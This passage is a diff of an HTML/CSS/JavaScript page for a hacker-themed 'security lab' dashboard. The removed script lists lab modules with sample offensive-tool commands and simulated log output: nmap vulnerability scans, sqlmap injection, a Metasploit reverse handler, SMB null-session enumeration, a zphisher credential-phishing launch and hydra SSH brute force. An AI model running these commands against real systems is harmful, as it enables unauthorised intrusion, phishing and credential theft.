+      flex: 1;
+      padding: 10px;
+      background: transparent;
+      border: 1px solid var(--border);
+      color: var(--text-dim);
+      font-family: var(--font-display);
+      font-size: 12px;
+      letter-spacing: 1px;
+      cursor: pointer;
+      text-align: center;
+      transition: all 0.2s ease;
+    }
+
+    .switch-tab.active {
+      border-color: var(--cyan);
+      color: var(--cyan);
+      background: var(--cyan-dim);
+      box-shadow: var(--cyan-glow);
+    }
+
+    /* Main War Room HUD Layout */
+    .war-room-container {
+      display: grid;
+      grid-template-columns: 380px 1fr;
+      height: calc(100vh - 61px);
+      overflow: hidden;
+    }
+
+    /* Left Sidebar: Lab Catalog */
+    .lab-catalog {
+      background: var(--bg-panel);
+      border-right: 1px solid var(--border);
+      display: flex;
+      flex-direction: column;
+      overflow: hidden;
+    }
+
+    .catalog-search {
+      padding: 16px;
+      border-bottom: 1px solid var(--border);
+      background: rgba(1, 4, 8, 0.4);
+    }
+
+    .search-input {
+      width: 100%;
+      background: #010408;
+      border: 1px solid var(--border);
+      color: var(--cyan);
+      padding: 10px 14px;
+      font-family: var(--font-code);
+      font-size: 13px;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    .search-input:focus {
+      border-color: var(--cyan);
+      box-shadow: 0 0 10px rgba(0, 229, 255, 0.2);
+    }
+
+    .category-filters {
+      display: flex;
+      gap: 6px;
+      margin-top: 10px;
+      overflow-x: auto;
+      padding-bottom: 4px;
+    }
+
+    .category-filters::-webkit-scrollbar {
+      height: 3px;
+    }
+    .category-filters::-webkit-scrollbar-thumb {
+      background: var(--border);
+    }
+
+    .filter-btn {
+      background: transparent;
+      border: 1px solid var(--border);
+      color: var(--text-dim);
+      font-family: var(--font-code);
+      font-size: 10px;
+      padding: 4px 8px;
+      cursor: pointer;
+      white-space: nowrap;
+      text-transform: uppercase;
+    }
+
+    .filter-btn.active, .filter-btn:hover {
+      border-color: var(--cyan);
+      color: var(--cyan);
+      background: var(--cyan-dim);
+    }
+
+    .lab-items-list {
+      flex: 1;
+      overflow-y: auto;
+      padding: 12px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .lab-items-list::-webkit-scrollbar {
+      width: 4px;
+    }
+    .lab-items-list::-webkit-scrollbar-thumb {
+      background: var(--border);
+    }
+
+    /* Lab Card */
+    .lab-card {
+      background: var(--bg-card);
+      border: 1px solid var(--border);
+      padding: 14px;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      position: relative;
+    }
+
+    .lab-card:hover {
+      background: var(--bg-card-hover);
+      border-color: var(--cyan);
+      transform: translateX(4px);
+    }
+
+    .lab-card.active {
+      background: #05162a;
+      border-color: var(--cyan);
+      box-shadow: 0 0 15px rgba(0, 229, 255, 0.25);
+    }
+
+    .lab-card.active::before {
+      content: '';
+      position: absolute;
+      left: 0;
+      top: 0;
+      bottom: 0;
+      width: 3px;
+      background: var(--cyan);
+      box-shadow: var(--cyan-glow);
+    }
+
+    .card-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 6px;
+    }
+
+    .card-badge {
+      font-size: 9px;
+      letter-spacing: 1.5px;
+      color: var(--cyan);
+      font-family: var(--font-display);
+    }
+
+    .card-category {
+      font-size: 9px;
+      text-transform: uppercase;
+      padding: 2px 6px;
+      background: rgba(0,0,0,0.4);
+      border: 1px solid var(--border);
+      color: var(--text-dim);
+    }
+
+    .card-title {
+      font-family: var(--font-display);
+      font-size: 13px;
+      font-weight: 700;
+      color: #fff;
+      letter-spacing: 1px;
+      margin-bottom: 4px;
+    }
+
+    .card-desc {
+      font-size: 11px;
+      color: var(--text-dim);
+      line-height: 1.4;
+      display: -webkit-box;
+      -webkit-line-clamp: 2;
+      -webkit-box-orient: vertical;
+      overflow: hidden;
+    }
+
+    /* Right Panel: War Room Execution & Cheatsheet */
+    .lab-execution-chamber {
+      display: flex;
+      flex-direction: column;
+      height: 100%;
+      overflow: hidden;
+      background: var(--bg-base);
+    }
+
+    /* Chamber Top Control Bar */
+    .chamber-header {
+      padding: 20px 28px;
+      border-bottom: 1px solid var(--border);
+      background: rgba(3, 15, 30, 0.4);
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      gap: 20px;
+    }
+
+    .selected-lab-title {
+      font-family: var(--font-display);
+      font-size: 22px;
+      font-weight: 900;
+      color: #fff;
+      letter-spacing: 2px;
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .selected-lab-title .accent {
+      color: var(--cyan);
+      text-shadow: var(--cyan-glow);
+    }
+
+    .selected-lab-meta {
+      font-size: 12px;
+      color: var(--text-dim);
+      margin-top: 6px;
+      letter-spacing: 0.5px;
+    }
+
+    .chamber-actions {
+      display: flex;
+      gap: 10px;
+    }
+
+    .btn-cyan-solid {
+      background: var(--cyan);
+      color: #010408;
+      font-family: var(--font-display);
+      font-size: 12px;
+      font-weight: 800;
+      padding: 10px 20px;
+      border: none;
+      cursor: pointer;
+      letter-spacing: 1.5px;
+      box-shadow: 0 0 15px rgba(0, 229, 255, 0.4);
+      transition: all 0.2s ease;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      white-space: nowrap;
+    }
+
+    .btn-cyan-solid:hover {
+      background: #33ecff;
+      box-shadow: 0 0 25px rgba(0, 229, 255, 0.7);
+      transform: translateY(-1px);
+    }
+
+    .btn-wireframe {
+      background: transparent;
+      color: var(--cyan);
+      font-family: var(--font-display);
+      font-size: 12px;
+      padding: 10px 16px;
+      border: 1px solid var(--cyan);
+      cursor: pointer;
+      letter-spacing: 1px;
+      transition: all 0.2s ease;
+      white-space: nowrap;
+    }
+
+    .btn-wireframe:hover {
+      background: var(--cyan-dim);
+      box-shadow: var(--cyan-glow);
+    }
+
+    /* Content Area: Split Terminal & Commands Reference */
+    .chamber-content-scroll {
+      flex: 1;
+      overflow-y: auto;
+      padding: 24px 28px;
+      display: flex;
+      flex-direction: column;
+      gap: 24px;
+    }
+
+    .chamber-content-scroll::-webkit-scrollbar {
+      width: 6px;
+    }
+    .chamber-content-scroll::-webkit-scrollbar-thumb {
+      background: var(--border);
+    }
+
+    /* Terminal Console */
+    .terminal-container {
+      background: #01060e;
+      border: 1px solid var(--border);
+      display: flex;
+      flex-direction: column;
+      box-shadow: inset 0 0 30px rgba(0,0,0,0.8);
+    }
+
+    .terminal-topbar {
+      background: #020a16;
+      border-bottom: 1px solid var(--border);
+      padding: 8px 14px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-size: 11px;
+      letter-spacing: 1px;
+      color: var(--text-dim);
+    }
+
+    .terminal-dots {
+      display: flex;
+      gap: 6px;
+    }
+    .tdot {
+      width: 8px;
+      height: 8px;
+      border-radius: 50%;
+      background: var(--border);
+    }
+    .tdot.active {
+      background: var(--cyan);
+      box-shadow: 0 0 6px var(--cyan);
+    }
+
+    .terminal-body {
+      padding: 16px;
+      min-height: 220px;
+      max-height: 320px;
+      overflow-y: auto;
+      font-family: var(--font-code);
+      font-size: 12px;
+      line-height: 1.6;
+      color: var(--cyan);
+    }
+
+    .terminal-body::-webkit-scrollbar {
+      width: 4px;
+    }
+    .terminal-body::-webkit-scrollbar-thumb {
+      background: var(--border);
+    }
+
+    .term-line {
+      margin-bottom: 4px;
+      word-break: break-all;
+    }
+    .term-cmd { color: #ffffff; font-weight: bold; }
+    .term-success { color: var(--green); }
+    .term-warn { color: #ffd700; }
+    .term-err { color: var(--red); }
+    .term-dim { color: var(--text-dim); }
+
+    .terminal-input-bar {
+      display: flex;
+      align-items: center;
+      background: #010408;
+      border-top: 1px solid var(--border);
+      padding: 8px 14px;
+    }
+
+    .term-prompt {
+      color: var(--cyan);
+      font-weight: bold;
+      margin-right: 10px;
+      font-size: 13px;
+    }
+
+    .term-input {
+      flex: 1;
+      background: transparent;
+      border: none;
+      outline: none;
+      font-family: var(--font-code);
+      color: #fff;
+      font-size: 13px;
+    }
+
+    /* Command Reference Cheatsheet Section */
+    .reference-section-title {
+      font-family: var(--font-display);
+      font-size: 14px;
+      letter-spacing: 2px;
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 14px;
+      padding-bottom: 6px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .reference-section-title::before {
+      content: '//';
+      color: var(--cyan);
+      font-weight: bold;
+    }
+
+    .command-grid {
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 12px;
+    }
+
+    .command-box {
+      background: var(--bg-card);
+      border: 1px solid var(--border);
+      padding: 14px 18px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      transition: all 0.2s ease;
+    }
+
+    .command-box:hover {
+      border-color: var(--border-bright);
+      background: #041427;
+    }
+
+    .cmd-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .cmd-label {
+      font-family: var(--font-display);
+      font-size: 12px;
+      letter-spacing: 1px;
+      color: #ffffff;
+      font-weight: 700;
+    }
+
+    .cmd-actions {
+      display: flex;
+      gap: 6px;
+    }
+
+    .btn-action-sm {
+      background: rgba(0, 229, 255, 0.08);
+      border: 1px solid var(--border);
+      color: var(--cyan);
+      font-family: var(--font-code);
+      font-size: 11px;
+      padding: 3px 8px;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+
+    .btn-action-sm:hover {
+      background: var(--cyan);
+      color: #010408;
+      box-shadow: 0 0 8px var(--cyan);
+    }
+
+    .cmd-syntax-wrapper {
+      background: #010408;
+      border: 1px solid #061e2c;
+      padding: 8px 12px;
+      font-family: var(--font-code);
+      font-size: 12.5px;
+      color: var(--cyan);
+      overflow-x: auto;
+      white-space: pre-wrap;
+    }
+
+    .cmd-explanation {
+      font-size: 11.5px;
+      color: var(--text-dim);
+      line-height: 1.4;
+    }
+
+    /* Bottom Telemetry Bar */
+    .telemetry-footer {
+      border-top: 1px solid var(--border);
+      background: rgba(3, 10, 20, 0.95);
+      padding: 10px 24px;
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      font-size: 11px;
+      font-family: var(--font-display);
+      letter-spacing: 1px;
+      color: var(--text-dim);
+    }
+
+    .telemetry-items {
+      display: flex;
+      gap: 20px;
+      flex-wrap: wrap;
+    }
+
+    .telemetry-val {
+      color: var(--cyan);
+      font-weight: 700;
+    }
+
+    /* Responsive Adjustments */
+    @media (max-width: 992px) {
+      .view-switcher {
+        display: flex;
+      }
+
+      .war-room-container {
+        grid-template-columns: 1fr;
+        height: auto;
+        min-height: calc(100vh - 105px);
+      }
+
+      .lab-catalog {
+        display: flex;
+      }
+
+      .lab-execution-chamber {
+        display: none;
+      }
+
+      /* State when mobile toggles to view chamber */
+      .show-chamber .lab-catalog {
+        display: none;
+      }
+      .show-chamber .lab-execution-chamber {
+        display: flex;
+      }
+
+      .chamber-header {
+        flex-direction: column;
+      }
+
+      .chamber-actions {
+        width: 100%;
+      }
+
+      .chamber-actions button {
+        flex: 1;
+      }
+    }
+  </style>
 </head>
 <body>
-    <!-- TOP NAVIGATION -->
-    <header class="top-nav">
-        <a href="index.html" class="brand">
-            <span class="brand-logo">DX08</span><span class="brand-caption">DARK CYBER XZ<small>RESEARCH DIVISION</small></span>
-        </a>
-        <div class="nav-controls">
-            <button class="sfx-toggle active" id="sfxToggle" onclick="toggleAudio()">[SFX: ACTIVE]</button>
-            <nav class="nav-links">
-                <a href="index.html">DASHBOARD</a>
-                <a href="labs.html" class="active">MODULES & LABS</a>
-            </nav>
+
+  <!-- Top Tactical Header -->
+  <header class="header-bar">
+    <div class="brand-title">
+      <span>DARK CYBER XZ</span>
+      <span style="color: var(--border);">//</span>
+      <span class="cyan-glitch">BLACKSITE RESEARCH DIVISION</span>
+    </div>
+    <div class="status-badge">
+      <div class="pulse-dot"></div>
+      <span>SYSTEM: SECURE // CLEARANCE: LVL-5</span>
+    </div>
+  </header>
+
+  <!-- Mobile View Toggle Switcher -->
+  <div class="view-switcher" id="mobileSwitcher">
+    <button class="switch-tab active" id="tabCatalog" onclick="switchView('catalog')">LAB DIRECTORY</button>
+    <button class="switch-tab" id="tabChamber" onclick="switchView('chamber')">WAR ROOM TERMINAL</button>
+  </div>
+
+  <!-- Main War Room Container -->
+  <main class="war-room-container" id="warRoomContainer">
+
+    <!-- Left Sidebar: Lab Catalog -->
+    <aside class="lab-catalog">
+      <div class="catalog-search">
+        <input type="text" id="toolSearch" class="search-input" placeholder="SEARCH RECON / EXPLOIT / CRACKING MODULES..." oninput="filterTools()">
+        <div class="category-filters">
+          <button class="filter-btn active" onclick="setCategory('ALL', this)">ALL (16)</button>
+          <button class="filter-btn" onclick="setCategory('RECON', this)">RECON</button>
+          <button class="filter-btn" onclick="setCategory('EXPLOIT', this)">EXPLOIT</button>
+          <button class="filter-btn" onclick="setCategory('CRACKING', this)">CRACKING</button>
+          <button class="filter-btn" onclick="setCategory('ADVERSARY', this)">ADVERSARY</button>
         </div>
-    </header>
-    <!-- RESEARCH ENVIRONMENT STATUS STRIP -->
-    <div class="status-strip">
-        <div class="status-tag">
-            <span class="pulse-dot"></span>
-            <span>// DARK CYBER XZ : PRIVATE RESEARCH ENVIRONMENT</span>
+      </div>
+
+      <div class="lab-items-list" id="labList">
+        <!-- Rendered via JS -->
+      </div>
+    </aside>
+
+    <!-- Right Panel: Execution Chamber & Cheatsheet -->
+    <section class="lab-execution-chamber">
+
+      <!-- Chamber Header -->
+      <div class="chamber-header">
+        <div>
+          <h1 class="selected-lab-title" id="activeToolName">
+            <span class="accent">//</span> NMAP RECON ENGINE
+          </h1>
+          <p class="selected-lab-meta" id="activeToolMeta">
+            CATEGORY: NETWORK RECONNAISSANCE // ID: LAB-02 // ADVERSARY CLEARANCE ACTIVE
+          </p>
         </div>
-        <div class="status-right"><span>BLACKSITE / 08</span><i></i><span>NODE DX-08</span><i></i><span>OWNER CONTROLLED</span></div>
-    </div>
-    <!-- MOBILE VIEW SWITCHER -->
-    <div class="mobile-nav-tabs" id="mobileNavTabs">
-        <button class="mobile-tab-btn active" id="mobTabModules" onclick="switchMobileTab('modules')">
-            📂 ENVIRONMENTS (16)
-        </button>
-        <button class="mobile-tab-btn" id="mobTabConsole" onclick="switchMobileTab('console')">
-            ⚡ TERMINAL & TELEMETRY
-        </button>
-    </div>
-    <!-- MAIN WAR ROOM HUD LAYOUT -->
-    <div class="main-layout mobile-view-modules" id="mainLayout">
-        <!-- LEFT COLUMN: ENVIRONMENTS & ARSENAL -->
-        <aside class="modules-panel" id="modulesPanel">
-            <div class="panel-heading">
-                <div class="section-kicker">01 / ENVIRONMENT DIRECTORY</div><h2 class="hero-title-glitch">THE LABS<span class="title-period">.</span></h2>
-                <p class="hero-subtext">A private collection of research systems, specialist toolchains and controlled environments. Select a module to inspect its interface.</p>
+        <div class="chamber-actions">
+          <button class="btn-cyan-solid" onclick="executeCurrentLab()">
+            <span>ENTER THE LAB</span> &gt;&gt;
+          </button>
+          <button class="btn-wireframe" onclick="clearTerminal()">CLEAR BUFFER</button>
+        </div>
+      </div>
+
+      <!-- Scrollable Chamber Content -->
+      <div class="chamber-content-scroll">
+
+        <!-- Live CLI Sandbox -->
+        <div class="terminal-container">
+          <div class="terminal-topbar">
+            <div class="terminal-dots">
+              <div class="tdot active"></div>
+              <div class="tdot"></div>
+              <div class="tdot"></div>
             </div>
-            <div class="search-box">
-                <input type="text" id="searchInput" placeholder="SEARCH LABS, PAYLOADS, NODES..." oninput="filterModules()">
-            </div>
-            <div class="category-chips">
-                <button class="chip active" onclick="setCategory('all', this)">ALL (16)</button>
-                <button class="chip" onclick="setCategory('core', this)">AI LAB</button>
-                <button class="chip" onclick="setCategory('defensive', this)">NETWORK LAB</button>
-                <button class="chip" onclick="setCategory('offensive', this)">WEB LAB</button>
-                <button class="chip" onclick="setCategory('custom', this)">CUSTOM LAB</button>
-                <button class="chip" onclick="setCategory('advanced', this)">ADVANCED</button>
-            </div>
-            <div class="modules-list" id="modulesList">
-                <!-- Dynamically populated -->
-            </div>
-        </aside>
-        <!-- RIGHT COLUMN: ACTIVE CONSOLE, TERMINAL & SYSTEM TELEMETRY -->
-        <main class="console-panel" id="consolePanel">
-            
-            <!-- Hero Banner -->
-            <div class="hero-banner">
-                <div class="banner-left">
-                    <h1 id="heroTitle">AI LAB</h1>
-                    <p id="heroDesc">Experiment with AI security, prompt behavior, heuristic model evasion, and neural telemetry testing.</p>
-                </div>
-                <div class="banner-tags">
-                    <div class="tag-pill">ENGINE: <strong id="heroEngine">DX08-NEURAL</strong></div>
-                    <div class="tag-pill">STATUS: <strong id="heroStatus">ISOLATED</strong></div>
-                </div>
-            </div>
-            <!-- Command Action Bar -->
-            <div class="command-bar">
-                <div class="command-header">
-                    <span>EXECUTION SYNTAX // CLI PREVIEW</span>
-                    <div class="command-actions">
-                        <button class="btn-wireframe" onclick="copyCommand()">COPY SYNTAX</button>
-                        <button class="btn-wireframe" onclick="clearTerminal()">CLEAR BUFFER</button>
-                        <button class="btn-cyan-solid" id="runBtn" onclick="runExecution()">ENTER THE LAB</button>
-                    </div>
-                </div>
-                <div class="cmd-preview">
-                    <code id="commandPreview">python3 dx08_ai_engine.py --mode=audit --telemetry=realtime --heuristic=strict</code>
-                    <span style="font-size: 11px; color: var(--text-muted);" id="syntaxTag">STANDBY</span>
-                </div>
-            </div>
-            <!-- Terminal Buffer -->
-            <div class="terminal-container">
-                <div class="terminal-header">
-                    <div>DARKXCYBERXZ08 TERMINAL BUFFER (TTY-1)</div>
-                    <div id="terminalStatus" style="color: var(--cyan);">ONLINE // READY</div>
-                </div>
-                <div class="terminal-body" id="terminalBody">
-                    <div class="log-line">
-                        <span class="log-time">[BOOT]</span>
-                        <span class="log-text log-success">RESEARCH ENVIRONMENT MOUNTED: DARKXCYBERXZ08 KERNEL v2.4.</span>
-                    </div>
-                    <div class="log-line">
-                        <span class="log-time">[INIT]</span>
-                        <span class="log-text log-info">Neural telemetry uplink verified. Web Audio synthesis active.</span>
-                    </div>
-                    <div class="log-line">
-                        <span class="log-time">[READY]</span>
-                        <span class="log-text log-dim">Select an environment card or trigger 'ENTER THE LAB' to begin execution.</span>
-                    </div>
-                </div>
-                <!-- CLI Input -->
-                <div class="cli-prompt-container">
-                    <span class="cli-symbol">dx08@root:~#</span>
-                    <input type="text" class="cli-input" id="cliInput" placeholder="Enter command (e.g. help, run, clear, mount nmap)..." onkeydown="handleCliInput(event)">
-                </div>
-            </div>
-            <!-- SYSTEM TELEMETRY BOX (EXACT STYLE OF SCREENSHOT 2) -->
-            <div class="system-telemetry-box">
-                <div class="telemetry-title"><span>DX08 / SYSTEM TELEMETRY</span><span class="telemetry-live">LIVE FEED</span></div>
-                <div class="telemetry-grid">
-                    <div class="telemetry-row">
-                        <span class="label">SYSTEM</span>
-                        <span class="val">ONLINE</span>
-                    </div>
-                    <div class="telemetry-row">
-                        <span class="label">RESEARCH</span>
-                        <span class="val">ACTIVE</span>
-                    </div>
-                    <div class="telemetry-row">
-                        <span class="label">LABS</span>
-                        <span class="val">016</span>
-                    </div>
-                    <div class="telemetry-row">
-                        <span class="label">SANDBOX</span>
-                        <span class="val">SAFE</span>
-                    </div>
-                    <div class="telemetry-row">
-                        <span class="label">NETWORK</span>
-                        <span class="val">SECURE</span>
-                    </div>
-                    <div class="telemetry-row">
-                        <span class="label">LATENCY</span>
-                        <span class="val" id="telemetryLatency">22ms</span>
-                    </div>
-                </div>
-                <div class="telemetry-meta">
-                    <span>NODE: DX-08</span>
-                    <span>ENV: RESEARCH</span>
-                    <span>SIG: 98.6%</span>
-                </div>
-            </div>
-        </main>
-    </div>
-    <script>
-        /* AUDIO SYNTHESIZER */
-        let audioEnabled = true;
-        let audioCtx = null;
-        function initAudio() {
-            if (!audioCtx) {
-                const AudioContext = window.AudioContext || window.webkitAudioContext;
-                if (AudioContext) audioCtx = new AudioContext();
-            }
-        }
-        function playSfx(type) {
-            if (!audioEnabled) return;
-            initAudio();
-            if (!audioCtx) return;
-            const now = audioCtx.currentTime;
-            const osc = audioCtx.createOscillator();
-            const gain = audioCtx.createGain();
-            osc.connect(gain);
-            gain.connect(audioCtx.destination);
-            if (type === 'click') {
-                osc.type = 'sine';
-                osc.frequency.setValueAtTime(800, now);
-                osc.frequency.exponentialRampToValueAtTime(300, now + 0.04);
-                gain.gain.setValueAtTime(0.08, now);
-                gain.gain.exponentialRampToValueAtTime(0.001, now + 0.04);
-                osc.start(now);
-                osc.stop(now + 0.04);
-            } else if (type === 'exec') {
-                osc.type = 'sawtooth';
-                osc.frequency.setValueAtTime(220, now);
-                osc.frequency.exponentialRampToValueAtTime(880, now + 0.12);
-                gain.gain.setValueAtTime(0.12, now);
-                gain.gain.exponentialRampToValueAtTime(0.001, now + 0.12);
-                osc.start(now);
-                osc.stop(now + 0.12);
-            } else if (type === 'stream') {
-                osc.type = 'triangle';
-                osc.frequency.setValueAtTime(1100 + Math.random() * 300, now);
-                gain.gain.setValueAtTime(0.02, now);
-                gain.gain.exponentialRampToValueAtTime(0.001, now + 0.02);
-                osc.start(now);
-                osc.stop(now + 0.02);
-            }
-        }
-        function toggleAudio() {
-            audioEnabled = !audioEnabled;
-            const btn = document.getElementById('sfxToggle');
-            if (btn) {
-                btn.textContent = audioEnabled ? '[SFX: ACTIVE]' : '[SFX: MUTED]';
-                btn.classList.toggle('active', audioEnabled);
-            }
-            if (audioEnabled) playSfx('click');
-        }
-        /* 16 LABS & MODULES DATABASE */
-        const DB = {
-            ai_core: {
-                id: 'ai_core',
-                badge: 'LAB // 01 // ACTIVE',
-                name: 'AI LAB',
-                category: 'core',
-                envTag: 'ENV // RESEARCH',
-                engine: 'DX08-NEURAL-V2',
-                status: 'ISOLATED',
-                desc: 'Experiment with AI security, prompt behavior, heuristic model evasion, and neural telemetry testing.',
-                command: 'python3 dx08_ai_engine.py --mode=audit --telemetry=realtime --heuristic=strict',
-                logs: [
-                    { time: '00:01', type: 'info', text: '[AI_CORE] Initializing Neural Network Tensor Matrix weights...' },
-                    { time: '00:02', type: 'info', text: '[AI_CORE] Hooking live telemetry from network interfaces eth0, wlan0...' },
-                    { time: '00:03', type: 'success', text: '[AI_CORE] Heuristic engine configured: STRICT. Baseline entropy: 0.0142.' },
-                    { time: '00:04', type: 'dim', text: '[AI_CORE] Scanning local processes for execution anomalies...' },
-                    { time: '00:05', type: 'success', text: '[AI_CORE] Audit complete. Zero hostile process hooks detected in namespace.' }
-                ]
-            },
-            nmap: {
-                id: 'nmap',
-                badge: 'LAB // 02 // ACTIVE',
-                name: 'NETWORK LAB',
-                category: 'defensive',
-                envTag: 'ENV // CONTROLLED',
-                engine: 'NMAP v7.94',
-                status: 'CONTROLLED',
-                desc: 'Explore network discovery, raw SYN scanning, traffic behavior, and defensive packet analysis.',
-                command: 'nmap -sS -sV -O -p- -T4 10.0.0.1/24 --script=vuln -oN audit_recon.log',
-                logs: [
-                    { time: '00:01', type: 'info', text: 'Starting Nmap 7.94 ( https://nmap.org ) at ' + new Date().toUTCString() },
-                    { time: '00:02', type: 'info', text: 'Initiating SYN Stealth Scan against subnet 10.0.0.1/24 [65535 ports]' },
-                    { time: '00:03', type: 'success', text: 'Discovered open port 22/tcp on 10.0.0.45 (OpenSSH 8.9p1 Ubuntu)' },
-                    { time: '00:04', type: 'success', text: 'Discovered open port 80/tcp on 10.0.0.45 (nginx 1.18.0)' },
-                    { time: '00:05', type: 'warning', text: 'Discovered open port 445/tcp on 10.0.0.88 (Microsoft-DS smb)' },
-                    { time: '00:06', type: 'success', text: 'Nmap done: 256 IP addresses (3 hosts up) scanned in 14.28 seconds.' }
-                ]
-            },
-            sqlmap: {
-                id: 'sqlmap',
-                badge: 'LAB // 03 // ACTIVE',
-                name: 'WEB LAB',
-                category: 'offensive',
-                envTag: 'ENV // ISOLATED',
-                engine: 'SQLMAP v1.8',
-                status: 'ISOLATED',
-                desc: 'Learn application security concepts, parameter injections, and defensive sanitization models.',
-                command: 'sqlmap -u "https://target.lan/api?id=1" --batch --dbs --random-agent --level=3',
-                logs: [
-                    { time: '00:01', type: 'info', text: '[*] Testing connection to target web application' },
-                    { time: '00:02', type: 'success', text: '[+] Parameter \'id\' is vulnerable to boolean-based blind SQLi' },
-                    { time: '00:03', type: 'success', text: '[+] Backend DBMS identified: PostgreSQL >= 14.0' },
-                    { time: '00:04', type: 'info', text: '[*] Available databases [3]: [public, app_production, audit_vault]' }
-                ]
-            },
-            gobuster: {
-                id: 'gobuster',
-                badge: 'LAB // 04 // ACTIVE',
-                name: 'DIR ENUM LAB',
-                category: 'defensive',
-                envTag: 'ENV // SANDBOX',
-                engine: 'GOBUSTER v3.6',
-                status: 'SANDBOX',
-                desc: 'High-speed URI and DNS subdomain enumeration inside isolated benchmark namespaces.',
-                command: 'gobuster dir -u https://target.lan -w /usr/share/wordlists/dirbuster/common.txt -t 50',
-                logs: [
-                    { time: '00:01', type: 'info', text: '[+] Target Url: https://target.lan' },
-                    { time: '00:02', type: 'success', text: '/admin                (Status: 301) [Size: 178]' },
-                    { time: '00:03', type: 'success', text: '/api/v1               (Status: 200) [Size: 4210]' },
-                    { time: '00:04', type: 'warning', text: '/.env                 (Status: 200) [Size: 840]' }
-                ]
-            },
-            metasploit: {
-                id: 'metasploit',
-                badge: 'LAB // 05 // ACTIVE',
-                name: 'EXPLOIT HUD LAB',
-                category: 'offensive',
-                envTag: 'ENV // ISOLATED',
-                engine: 'MSFCONSOLE v6.4',
-                status: 'ISOLATED',
-                desc: 'Full-spectrum penetration verification and payload handling in sandboxed network topologies.',
-                command: 'msfconsole -q -x "use exploit/multi/handler; set LPORT 4444; run"',
-                logs: [
-                    { time: '00:01', type: 'info', text: '[*] Starting reverse TCP handler on 0.0.0.0:4444' },
-                    { time: '00:02', type: 'success', text: '[*] Meterpreter session 1 opened (10.0.0.2 -> 10.0.0.45)' },
-                    { time: '00:03', type: 'warning', text: 'meterpreter > sysinfo -> Linux ubuntu 5.15.0-88-generic' }
-                ]
-            },
-            nikto: {
-                id: 'nikto',
-                badge: 'LAB // 06 // ACTIVE',
-                name: 'WEB VULN LAB',
-                category: 'defensive',
-                envTag: 'ENV // RESEARCH',
-                engine: 'NIKTO v2.5',
-                status: 'RESEARCH',
-                desc: 'Web server security assessment identifying misconfigurations and dangerous HTTP headers.',
-                command: 'nikto -h https://target.lan -ssl -Tuning 123bde -C all',
-                logs: [
-                    { time: '00:01', type: 'info', text: '- Nikto v2.5.0 / Target IP: 10.0.0.45 / Port: 443' },
-                    { time: '00:02', type: 'warning', text: '+ Server: Apache/2.4.41 appears to be outdated.' },
-                    { time: '00:03', type: 'danger', text: '+ Cookie session_id created without Secure flag.' }
-                ]
-            },
-            enum4linux: {
-                id: 'enum4linux',
-                badge: 'LAB // 07 // ACTIVE',
-                name: 'SMB AUDIT LAB',
-                category: 'defensive',
-                envTag: 'ENV // CONTROLLED',
-                engine: 'ENUM4LINUX-NG',
-                status: 'CONTROLLED',
-                desc: 'Windows and Samba information enumeration over IPC$ and RPC null sessions.',
-                command: 'enum4linux -a -u "guest" -p "" 10.0.0.88',
-                logs: [
-                    { time: '00:01', type: 'info', text: 'Starting enum4linux scan on 10.0.0.88' },
-                    { time: '00:02', type: 'success', text: '[+] Target OS: Windows Server 2019 Standard' },
-                    { time: '00:03', type: 'warning', text: '[+] Share: \\\\10.0.0.88\\SharedBackup [READ ACCESS]' }
-                ]
-            },
-            searchsploit: {
-                id: 'searchsploit',
-                badge: 'LAB // 08 // ACTIVE',
-                name: 'EXPLOIT-DB LAB',
-                category: 'defensive',
-                envTag: 'ENV // OFFLINE',
-                engine: 'OFFSEC DB v2024.1',
-                status: 'OFFLINE',
-                desc: 'Local offline search engine mapping software versions to known CVE advisories.',
-                command: 'searchsploit OpenSSH 8.9 --colour --json',
-                logs: [
-                    { time: '00:01', type: 'info', text: 'Querying local Exploit-Database git index...' },
-                    { time: '00:02', type: 'success', text: 'OpenSSH 8.9p1 - RegreSSHion Remote Code Execution' }
-                ]
-            },
-            zphisher: {
-                id: 'zphisher',
-                badge: 'LAB // 09 // ACTIVE',
-                name: 'CRED HARVEST LAB',
-                category: 'offensive',
-                envTag: 'ENV // ISOLATED',
-                engine: 'ZPHISHER AUTO',
-                status: 'ISOLATED',
-                desc: 'Multi-template social engineering test harness validating user awareness telemetry.',
-                command: 'bash zphisher.sh --tunnel cloudflared --port 8080',
-                logs: [
-                    { time: '00:01', type: 'info', text: '[*] Initializing Cloudflared tunnel subsystem...' },
-                    { time: '00:02', type: 'success', text: '[+] Ingress URL generated: https://auth-verify.trycloudflare.com' }
-                ]
-            },
-            hydra: {
-                id: 'hydra',
-                badge: 'LAB // 10 // ACTIVE',
-                name: 'BRUTE FORCE LAB',
-                category: 'offensive',
-                envTag: 'ENV // SANDBOX',
-                engine: 'THC HYDRA v9.5',
-                status: 'SANDBOX',
-                desc: 'Parallelized network login auditor benchmarking password complexity enforcement.',
-                command: 'hydra -L users.txt -P rockyou.txt -t 16 -f ssh://10.0.0.45:22',
-                logs: [
-                    { time: '00:01', type: 'info', text: 'Hydra v9.5 - Starting SSH authentication benchmark' },
-                    { time: '00:02', type: 'danger', text: '[22][ssh] host: 10.0.0.45   login: admin   password: Password123' }
-                ]
-            },
-            john: {
-                id: 'john',
-                badge: 'LAB // 11 // ACTIVE',
-                name: 'HASH CRACK LAB',
-                category: 'offensive',
-                envTag: 'ENV // ISOLATED',
-                engine: 'JTR JUMBO v1.9',
-                status: 'ISOLATED',
-                desc: 'Adaptive password hash recovery and wordlist permutation rule benchmarking.',
-                command: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.shadow',
-                logs: [
-                    { time: '00:01', type: 'info', text: 'Loaded 4 password hashes with 4 different salts' },
-                    { time: '00:02', type: 'success', text: 'winter2024      (operator_1)' }
